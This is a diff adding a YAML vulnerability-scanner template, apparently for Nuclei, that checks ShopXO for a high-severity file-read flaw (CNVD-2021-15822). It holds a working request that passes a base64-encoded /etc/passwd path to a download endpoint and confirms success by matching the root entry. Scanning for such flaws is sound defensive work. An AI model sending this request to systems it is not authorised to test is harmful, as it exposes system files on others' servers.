@@ -1,0 +1,29 @@
+id: CNVD-2021-15822
+info:
+  name: ShopXO Download File Read
+  severity: high
+  tags:
+  - cnvd2021
+  - cnvd
+  - shopxo
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'GET /public/index.php?s=/index/qrcode/download/url/L2V0Yy9wYXNzd2Q=  HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
